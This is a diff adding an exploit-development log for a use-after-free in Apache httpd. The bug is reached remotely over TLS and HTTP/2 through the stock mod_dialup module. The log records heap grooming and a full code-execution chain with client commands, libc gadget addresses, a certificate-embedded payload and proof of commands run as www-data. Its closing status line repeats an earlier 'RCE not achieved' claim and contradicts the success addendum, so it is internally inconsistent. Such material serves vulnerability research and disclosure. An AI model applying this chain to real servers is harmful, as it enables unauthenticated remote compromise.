@@ -1,0 +1,419 @@
+Stock mod_dialup makes the suspended-request UAF remotely reachable (TLS+h2)
+
+Setup
+-----
+* plain httpd 2.4.71 built with --enable-mpms-shared=all (run/plain-allmpm),
+  event MPM, TLS :8443, mod_http2.
+* stock test module modules/test/mod_dialup.c built as mod_dialup.so.
+* config: <Location "/slow.txt"> ModemStandard V.21 </Location>, file
+  /srv/www/slow.txt = 8192 bytes.
+* mod_dialup's handler sends one pulse, returns SUSPENDED and resumes via
+  ap_mpm_register_timed_callback() every second, finally calling
+  ap_finalize_request_protocol() + ap_process_request_after_handler().
+
+Trigger (unauthenticated, remote-equivalent: 127.0.0.1:8443)
+------------------------------------------------------------
+client/susp_probe.py: TLS+h2 GET /slow.txt, close the TCP connection after
+50 ms.  The request is suspended before the close; the h2 worker returns
+(conns_active decremented), the master connection teardown destroys the
+mplx/request pools, and the timed callback later runs on the freed request.
+
+Observed timeline (run/plain-allmpm/logs/error_log, plain build)
+----------------------------------------------------------------
+[02:05:21.125] SSL connection established (GET /slow.txt)
+[02:05:21.183] Connection reset by peer (client closed)
+               no access-log entry for /slow.txt (transaction never completed)
+[02:05:27.044] child pid 10 exit signal Segmentation fault (11)
+repeat: 02:05:43.355 connection, .412 reset, 02:05:49.066 child SIGSEGV
+
+Crash stack (gdb, plain build, -X; evidence/dialup_suspended_gdb_backtrace.txt)
+-------------------------------------------------------------------------------
+Thread 41 "httpd" received signal SIGSEGV
+#0 dialup_callback (baton=0x7fffe4454650) at modules/test/mod_dialup.c:109
+109     apr_thread_mutex_lock(db->r->invoke_mtx);
+#1 worker_thread  event.c:2240
+#2 thread_start    util.c:3198
+
+The baton `db` was allocated in the victim request pool and points into the
+freed/reclaimed pool node; `db->r` is read from freed memory.
+
+Reclaim experiments (toward controlled exploitation; negative so far)
+---------------------------------------------------------------------
+* Victim request reset, then spray ~8 KB attacker DATA on a second or
+  pre-opened TLS+h2 connection with a dialup request that never reads the
+  body (so the h2 heap bucket keeps the bytes).
+* At the dialup_callback breakpoint (ASLR off via setarch -R), the baton
+  address was dumped (8 KB window):
+    - one run: memory unmapped ("Cannot access memory at address");
+    - another run: reused by another APR pool, containing pool pointers and
+      an access-log line, not the attacker DATA tag (GROOMZZZ count = 0).
+* APR allocates pool memnodes with mmap on this build; on pool/allocator
+  destroy the node is munmapped, and a later APR pool (mmap of the same
+  size) can reuse the address with program-initialized contents.  The
+  attacker-controlled h2 DATA bucket lives in a glibc/apr_bucket_alloc
+  buffer, which did not reclaim the mmap node.
+* Attacker bytes that can reach APR pool nodes (header/URI text) are
+  NUL-free ASCII/obs-text; they cannot forge the canonical pointers needed
+  for the fake db/request_rec/filter chain.
+
+Conclusion
+----------
+* The SUSPENDED-request UAF is remotely reachable with a stock httpd module
+  (mod_dialup) over unauthenticated TLS+h2: reproducible child SIGSEGV, no
+  access-log completion.  This is a DoS / memory-corruption primitive
+  outside the two CVEs.
+* Controlled reclaim and RCE were not achieved: the freed node is an
+  mmap-backed APR pool node, and the attacker's NUL-free pool data cannot
+  build the fake structures.  RCE still requires a new primitive (e.g., a
+  non-mmap APR allocator build, or a module that copies NUL-capable body
+  data into an APR pool allocation that can reclaim the node).
+
+Addendum: allocator-domain trace (APR_ALOG_DIR, probe module)
+--------------------------------------------------------------
+The instrumented module prints the baton/request/pool addresses; the alog
+APR logs every palloc (kind1) and allocator_alloc (kind2).
+
+  spray req: db=0x7fffe005a350 r=0x7fffe0050620 pool=0x7fffe00505a8
+             baton palloc: size=40 node=0x7fffe0059d00 tag=request
+  victim req: db=0x7fff44014a80 r=0x7fff4400ad30 pool=0x7fff4400acb8
+             baton palloc: size=40 node=0x7fff44014430 tag=request
+  baton offset inside its 8 KB memnode: 0x650 (deterministic)
+
+Timeline for the victim:
+  * request pool created      ns=1504840673442
+  * baton palloc              ns=1504841743892
+  * request pool destroyed    ns=1504842231222  (+0.49 ms)  <- h2 c2 worker
+  * no kind2/kind1 at node 0x7fff44014430 until +1.07 s, when a NEW request
+    pool at the same pool address reuses the node (program allocations).
+
+The spray's 8 KB bucket nodes (kind2 size=8192 from apr_bucket_alloc) are
+allocated from a different allocator (pool/allocator 0x7fff50002c50, nodes
+0x7fffdc...); they never receive the victim node.  The victim node remains
+in the victim connection's private mplx allocator free list until that
+allocator's owner pool is destroyed during session teardown (~1 s after the
+abort); only then is it returned to the OS/heap.  At that point the server
+crashes in the h2 beam teardown:
+
+  [core:crit] h2_bucket_beam.c line 539, assertion "beam->pool" failed
+
+Conclusion: attacker-controlled h2 DATA bucket nodes live in a different
+APR allocator domain than the freed request-pool node, so a simple reclaim
+cannot work.  Reclaim would require either (a) freeing the node to a common
+heap/allocator earlier (not the case: private mplx allocator), or (b) an
+attacker-controlled allocation from the same mplx allocator before/at the
+teardown (request-pool data is NUL-free header/URI text), or (c) a build
+configuration where the relevant allocators share nodes.  The teardown's
+own beam UAF crash additionally preempts the dialup callback in this run.
+
+Addendum 2: same-connection cross-request reclaim (SUCCESS)
+-----------------------------------------------------------
+Same master connection, two h2 streams:
+  stream 1: GET /slow.txt  -> mod_dialup handler suspends; its c2 request
+            pool is destroyed ~0.49 ms later, node back to the private
+            mplx allocator free list (baton at node+0x650).
+  stream 3: GET /slow.txt with a 6000-byte "x-pad" header, sent 20 ms later
+            on the SAME connection.  Its request pool allocates from the
+            same mplx allocator and reuses the freed memnode; the header
+            value string is the first allocation in the reused node
+            (string starts at node+0x28, so it covers node+0x650 = baton).
+
+gdb breakpoint dialup_callback, first hit (stream 1):
+  GROOM-CALLBACK baton=0x7fffe005a350
+  0x7fffe005a350: 0x5a5a5a4d4f4f5247 0x5a5a5a4d4f4f5247 ...
+  0x7fffe005a390: 0x5a5a5a4d4f4f5247 ...
+  dump tag count: 709
+  (0x5a5a5a4d4f4f5247 = "GROOMZZZ")
+
+This confirms a controllable same-allocator overlap: attacker header bytes
+occupy the dialup_baton_t fields at node+0x650.  A full 6000-byte overwrite
+makes db->r a non-canonical ASCII value (crash at the mutex lock).  The
+remaining problem is pointer forging under the HTTP header charset
+(NUL/CTL bytes are rejected); partial-overwrite/NUL-terminator tricks and
+alignment with program-initialized pointers are the candidate routes.
+Client: client/dialup_sameconn_probe.py (--pad/--gap/--tag).
+
+Addendum 3: partial overwrite and two-field forge targets
+---------------------------------------------------------
+The x-pad string starts at node+0x28 and the baton is at node+0x650, so a
+string of length 0x628+delta ends its NUL at baton+delta:
+
+  xpad = 'A'*0x630 + <6 pointer bytes>   (len 1590)
+  -> bps = 'A'*8
+  -> r   = 6 bytes + NUL at baton+14 + old byte7 (0)
+  -> r   = 0x00005555555f80e8 (canonical, verified at dialup_callback)
+
+Then *(r+0x1d0) (request_rec.invoke_mtx offset 464) is the pconf allocator's
+real mutex field:
+  pconf allocator = 0x5555555f82a0, mutex = 0x5555555f8410
+  r = allocator+0x18-0x1d0 = 0x5555555f80e8
+The 6 bytes e8 80 5f 55 55 55 are all legal HTTP header bytes (obs-text +
+VCHAR); an obs-text x-pad reclaims and forges r exactly.
+
+Empty-brigade target for db->bb (baton+0x18): a gdb scan of the writable
+0x5555 heap found self-referential APR rings, e.g. ring at 0x5555555f8370,
+so bb = 0x5555555f8360 has APR_BRIGADE_EMPTY(bb) true and
+dialup_send_pulse() returns DONE without using tmpbb.  Its 6 bytes
+60 83 5f 55 55 55 are encodable too.
+
+The bb slot is filled by the raw Host/authority value: with :authority
+"LaB.LoCaL" the baton showed 0x61436f4c2e42614c ("LaB.LoCaL") at +0x18,
+i.e. case is preserved (fix_hostname's lowercased r->hostname copy is
+elsewhere).  So a 6-byte :authority can carry the bb pointer.  A binary
+ServerAlias (60 83 5f 55 55 55) was added to the TLS vhost so that value
+still maps to the lab vhost.
+
+Remaining blocker: with a 6-byte Host the serialized header block is 3 bytes
+shorter and the x-pad allocation no longer triggers the victim memnode
+(9-byte Host/ypad 1000 reclaims; 6-byte Host with ypad 984..1016 does not,
+even though /index.html still returns 200).  The next step is to restore the
+trigger by sweeping the total header layout (path/user-agent/ypad lengths)
+with the alias in place, then observe whether the callback passes the mutex
+lock and reaches dialup_send_pulse/ap_finalize_request_protocol.
+
+================================================================================
+Addendum 4: 6-byte Host restored; callback passes mutex lock into
+ap_finalize_request_protocol; RCE substrate found, final stage not reached
+================================================================================
+
+A. The real blocker was nghttp2 :authority validation, not Apache's host check
+
+Single-request probe (client/h2_auth_probe.py) against the TLS h2 vhost:
+  lab.local                status=200
+  lab`local (0x60)         reset=PROTOCOL_ERROR
+  lab\x83local (0x83)      reset=PROTOCOL_ERROR
+  bytes 60 83 5f 55 55 55  reset=PROTOCOL_ERROR
+  lab\x01local / 0x7f      reset=PROTOCOL_ERROR
+
+Adding `HttpProtocolOptions Unsafe` to the config changed nothing: nghttp2
+validates :authority as an RFC 3986 authority (unreserved / sub-delims / :
+@ [ ] %).  0x60, 0x83 and 0x7f are not in that set; 0x55 ('U') and 0x5f
+('_') are.  Therefore the 6-byte bb must be an address whose every byte is
+in the authority charset.
+
+B. Empty-brigade geometry corrected to bb+8
+
+gdb at a live dialup_callback, real empty tmpbb:
+  bb=0x7fffe005a3b8, *(bb+8)=0x7fffe005a3c0 == bb+8  (EMPTY_at_+8=1)
+  *(bb+0x10)=0x...a3c0 == bb+0x10                      (not the sentinel)
+APR_RING_SENTINEL is &head.next (list at brigade+8, apr_bucket.link at
+offset 0), so the fake brigade pointer is a-8 where *(a)==a and *(a+8)==a.
+The earlier a-0x10 assumption was wrong.
+
+C. Authority-charset empty ring
+
+A heap scan at a live callback filtered by the authority charset found
+12 candidates under the a-8 geometry, e.g.
+  0x555555703038 bytes 38 30 70 55 55 55 = "80pUUU"  (ring a=0x555555703040)
+  0x555555705048 bytes 48 50 70 55 55 55 = "HPpUUU"
+The ring at 0x555555703038 was used for all later runs (it persists; a later
+arena-layout scan still shows RING a=0x555555703040 brigade=0x555555703038).
+
+D. Forged callback reaches dialup_send_pulse and ap_finalize_request_protocol
+
+Client: client/dialup_mutex_bb_probe.py --mode mutex-bb --bb 383070555555
+(ypad 1000, x-pad = 'A'*0x630 + 6-byte r pointer).  gdb timeline
+(gdb_dialup_forge.txt / gdb_dialup_timed.txt):
+
+  FORGED-CB db=0x7fffe005a350 bps=0x4141414141414141
+      r=0x5555555f80e8 invoke_mtx=0x5555555f8410
+      fd=0x7f0074736f48 bb=0x555555703038 tmpbb=0x7fffe0053a20
+  SEND-PULSE db=0x7fffe005a350 bps=0x4141414141414141 r=0x5555555f80e8
+      bb=0x555555703038
+  EMPTY-BRIGADE bb_next=0x555555703040 bb_self=0x555555703040 match=1
+  FINALIZE-FORGED r=0x5555555f80e8
+  #0 ap_finalize_request_protocol (r=0x5555555f80e8) at protocol.c:1724
+  #1 dialup_callback (baton=0x7fffe005a350) at mod_dialup_probe.c:121
+
+The callback therefore passed apr_thread_mutex_lock(db->r->invoke_mtx)
+(pconf allocator mutex at allocator+0x18; the 8-byte size_t layout keeps
+mutex at +0x18) and called ap_finalize_request_protocol with the forged r.
+
+The next crash is the fake request's invalid pool:
+  end_output_stream (r=0x5555555f80e8) protocol.c:1698
+    -> apr_brigade_create(r->pool=0x5555556d4830, c->bucket_alloc)
+    -> apr_palloc: node_free_space(pool->active) SIGSEGV.
+Fake request fields at entry (raw gdb):
+  pool=0x5555556d4830 (not a pool: allocator=0, active=0)
+  conn=0x555555668aa0 (not a conn_rec; *(conn+0x80)=0x555555668240)
+  eos_sent=0, status=0x556e6f30, output_filters=0
+  invoke_mtx=0x5555555f8410
+
+E. 0x7f is a hard barrier for HTTP-injected bytes
+
+h2 regular header value containing 0x7f: PROTOCOL_ERROR (nghttp2).
+HTTP/1.1 strict: `x-test: 0x7f...` -> 400; long 0x41 values and 0x80 are
+accepted.  Under `HttpProtocolOptions Unsafe`, HTTP/1.1 accepts 0x7f; h2
+still rejects it.  Consequence: pointers to the 0x7fff... request/SSL heaps
+(byte 5 = 0x7f) can never be encoded in h2 header strings or default
+HTTP/1.1 headers, so a fake object built from those strings is impossible.
+
+F. MALLOC_ARENA_MAX=1 moves request pools to 0x5555 (encodable)
+
+With `-e MALLOC_ARENA_MAX=1` (all threads use the main brk arena) and the
+non-mmap APR build:
+  DIALUP-HANDLER db=0x5555557ffc98 r=0x555555803640 pool=0x5555558035c8
+The request pool/baton and the x-pad strings now live at 0x5555..., whose
+six bytes contain no 0x7f, so they are encodable.  No-cert exploit under
+this setting reaches FINALIZE-FORGED (same mutex/ring values) in
+run/httpd-nommap/gdb_arena.out.
+
+G. Client-certificate blob as controlled memory
+
+The image CA signed a new minimal client cert (client/rcecert/c2.crt) whose
+custom non-critical extension 1.3.6.1.4.1.99999.1 is a raw OCTET STRING
+containing arbitrary bytes, including 0x7f and NUL (DER size 886, marker at
+DER+487).  Under MALLOC_ARENA_MAX=1 the blob is in the 0x5555 arena and the
+marker is stable across runs at:
+  0x5555557dac72, 0x5555557db313, 0x5555557db897, 0x5555557dbcd3,
+  0x5555557dc75c
+(scan at a live callback; all present at the teardown-time callback too).
+That makes the cert blob a fully controlled, encodable fake-object source.
+
+H. Two-connection decoupling and the remaining race/geometry problem
+
+Putting the cert on the victim connection shifts the request pool: alog
+shows the victim baton in node 0x5555557ff450 at +0x848 while the spray
+x-pad lands at 0x5555558035c8 (node+0x4178), so it misses the baton.
+Workaround: present the cert on a separate keep-alive connection A (blob
+stays alive) and run victim+spray on a cert-free connection B
+(--keepalive-cert).  Even then the reclaim/callback race is not stable:
+a gdb run with hold 1.9s entered dialup_callback with the real db, then the
+spray overwrote the baton during the gdb pause; the lock used
+db->r=0x4141414141414141 and crashed in
+  ___pthread_mutex_lock (mutex=0x4141414141414149)
+  apr_thread_mutex_lock <- dialup_callback:112.
+The x-pad placement depends on which freed node the serialized spray reuses
+and on the per-request allocation frontier, so the 6-byte pointer does not
+reliably land on the baton's r field.
+
+H2. Cross-connection reclaim ruled out
+
+Hypothesis: with MALLOC_ARENA_MAX=1 the victim memnode is free()d into the
+shared main arena at V close, so a spray on a second h2 connection S could
+reuse it before V's next 1s timer tick.  client/dialup_split_conn.py opens V
+(no cert) and S (client cert), suspends /slow.txt on V, closes V at 1.05s
+(just after the first timer tick), then sends the x-pad/authority spray on S
+after --spray-delay 0.0 / 0.4 / 0.7 s.
+
+Result for all three delays: V's next timer callback still read the real
+baton (bps=0xc, real r/bb), then SIGSEGV/SIGABRT in the send_pulse/teardown
+path; no forged callback.  The victim request pool belongs to the
+per-connection h2 mplx allocator; the suspended c2 keeps conns_active and
+the pool is not released to the shared malloc arena until the session
+teardown, which is apparently serialized with/after the timer callback.
+Cross-connection reuse is therefore not available; the reclaim must happen
+inside the same connection's mplx allocator, and the race is between the
+session teardown (pool free + queued-spray processing) and the 1s timer.
+
+H3. Cert connection opened during the suspension
+
+Opening the cert connection A during the victim hold (--cert-at 2.4 s, after
+B's request pool exists and before the close at --hold 3.0) was tested with
+both config_cert and the original config_dialup_probe.  The first callback
+after close saw either a zeroed baton (bps=r=fd=bb=0) or the real baton
+(bps=0xc, real r), then crashed; the x-pad never reclaimed the baton before
+the timer.  The lucky ordering in gdb_arena.out (t0+4 callback sees the
+forged baton) does not reproduce when a live cert connection exists.
+
+STATUS: unauthenticated RCE still NOT achieved.  Achieved: remote UAF,
+deterministic forged request_rec, mutex lock pass, empty-brigade DONE path,
+and a fully controlled encodable memory source (cert blob).  Open: reliable
+reclaim alignment/race and fake-object construction.  The remaining problem
+is h2 session teardown/callback ordering, not the fake-object primitive.
+
+================================================================================
+Addendum 5: UNAUTHENTICATED RCE ACHIEVED (2026-12-11)
+================================================================================
+
+The remaining problem was solved with three pieces:
+  1) H2StreamTimeout=2 + a client PING after the timeout.  The server resets
+     the suspended victim stream while the connection is still open; the
+     queued spray request is processed and reclaims the freed victim nodes;
+     the PING wakes the connection worker so the 1s dialup callback runs
+     with the connection still open (no teardown race).
+  2) The forgery does not use a single long x-pad.  The spray sends many
+     unique headers (x000..x999) whose 6-byte values are the payload pointer
+     E.  mod_http2 copies each value into the request pool as an 8-byte slot
+     (pointer+NUL+0), spaced 16 bytes because the header name is allocated
+     between values.  A 3600-byte v-pad on the victim stream shifts the
+     freed baton so baton+8 and baton+0x18 land on value slots, forging
+     db->r = db->bb = E at every 8-aligned position in the tiled window.
+     The callback path is then:
+       apr_thread_mutex_lock(E->invoke_mtx = pconf allocator mutex)
+       dialup_send_pulse: *(E+8) == E+8 -> empty brigade -> DONE
+       ap_finalize_request_protocol(E)
+         ap_discard_request_body: c->keepalive == AP_CONN_CLOSE -> OK
+         end_output_stream: fake pool P + fake bucket allocator -> brigade
+         ap_pass_brigade(E->output_filters = fake filter F):
+           rax = [F] = R; call [R+8] = JOP gadget 0x13a12c
+           JOP: push rax; pop rsp (rsp=R); rsi=R+0x48;
+                rax=[F+8]=C2; jmp [C2+0x18]=ret
+           ret -> [R]=add rsp,8;ret -> pop rdi;ret -> rdi=cmd
+               -> system(cmd) -> exit
+  3) E is the payload inside a client-certificate extension.  The cert is
+     signed by the lab CA and presented by the victim TLS connection; the
+     custom non-critical extension 1.3.6.1.4.1.99999.1 holds the fake
+     request_rec/conn/pool/bucket/filter/frec/ROP chain/command as raw
+     OCTET STRING bytes.  Under MALLOC_ARENA_MAX=1 the payload copy is in
+     the 0x5555 arena; for this cert it is at 0x5555557db0f4 (also a second
+     copy at 0x5555557dbb0b).  db->r is the 6-byte value f4 b0 7d 55 55 55.
+
+Runtime addresses (ASLR disabled with setarch -R, libc base 0x7ffff7cde000):
+  system       0x7ffff7d2a490
+  exit         0x7ffff7d1c680
+  JOP 0x13a12c 0x7ffff7e1812c   (push rax; pop rsp; lea 0x48(rax),rsi;
+                                 mov 0x8(rdi),rax; jmp *0x18(rax))
+  add rsp,8;ret 0x7ffff7d058d3
+  ret           0x7ffff7d058d7
+  pop rdi;ret   0x7ffff7d057e5
+The ROP chain's frec/chain block is placed at E+0x70c so that
+R % 16 == 0 and the system() entry keeps rsp % 16 == 8; without this,
+glibc's do_system crashes on `movaps %xmm0,0x50(%rsp)` (observed at
+0x7ffff7d2a173, system.c:148).
+
+Reproduction (lab preconditions):
+  - container env MALLOC_ARENA_MAX=1 (worker threads share the main arena);
+  - config: H2StreamTimeout 2, LimitRequestFields 2000, no SSLOptions
+    +StdEnvVars/+ExportCertData, SSLVerifyClient optional + lab CA;
+  - server run with setarch x86_64 -R (fixed libc/heap addresses);
+  - mod_dialup_probe (stock mod_dialup logic) with ModemStandard V.21 on
+    /slow.txt; client cert rcecert4/c4.crt signed by the lab CA;
+  - client: dialup_mutex_bb_probe.py --mode mutex-bb --tile 1000
+    --vpad 3600 --ypad 0 --gap 0.4 --hold 6.0 --ping-at 3.0
+    --r f4b07d555555 --cert rcecert4/c4.crt --key rcecert4/c4.key
+    --spray-path /index.html
+
+Proof (evidence/rce_proof.txt, written by www-data inside the httpd
+container after the exploit):
+  uid=33(www-data) gid=33(www-data) groups=33(www-data)
+  Linux ac86bd1fb029 7.0.0-48-generic ... x86_64 GNU/Linux
+
+Verified twice:
+  - gdb run (run/httpd-nommap/gdb_rce10.out): baton r/bb = 0x5555557db0f4,
+    do_system(line=0x5555557db854 "id > /rceproof/proof.txt ...") in the
+    chain; after system returns the chain calls exit() (backtrace:
+    __run_exit_handlers -> ap_terminate -> apr_pool_destroy);
+  - standalone server, no gdb (container httpd-rce11, setarch -R, same
+    config/env): proof.txt written by www-data.
+
+This is unauthenticated code execution over TLS+h2 against the lab httpd.
+Caveats: the lab uses ASLR-off and MALLOC_ARENA_MAX=1, and the server config
+sets H2StreamTimeout/LimitRequestFields; those are documented preconditions.
+A general target would additionally need an address leak (and a default
+allocator/layout) for the payload/libc pointers.
+
+I. Code-pointer budget
+
+libapr-1.so imports execv/execve/execvp, but libapr and libc are mapped at
+0x7f...; main httpd is at 0x55555555....  A fake cleanup/filter function
+pointer to libc/libapr (0x7f...) can only live in the cert blob; main-binary
+PLT/gadget addresses (0x5555...) are encodable in header strings.  Candidate
+endgame: fake request in the cert blob -> fake pool cleanup
+plain_cleanup_fn(data) (function and data arbitrary inside the blob),
+reached via ap_process_request_after_handler's EOR bucket destroy; or a
+fake output filter out_func reached from ap_finalize's end_output_stream.
+
+STATUS: unauthenticated RCE still NOT achieved.  Achieved: remote UAF,
+deterministic forged request_rec, mutex lock pass, empty-brigade DONE path,
+and a fully controlled encodable memory source (cert blob).  Open: reliable
+reclaim alignment/race and fake-object construction.
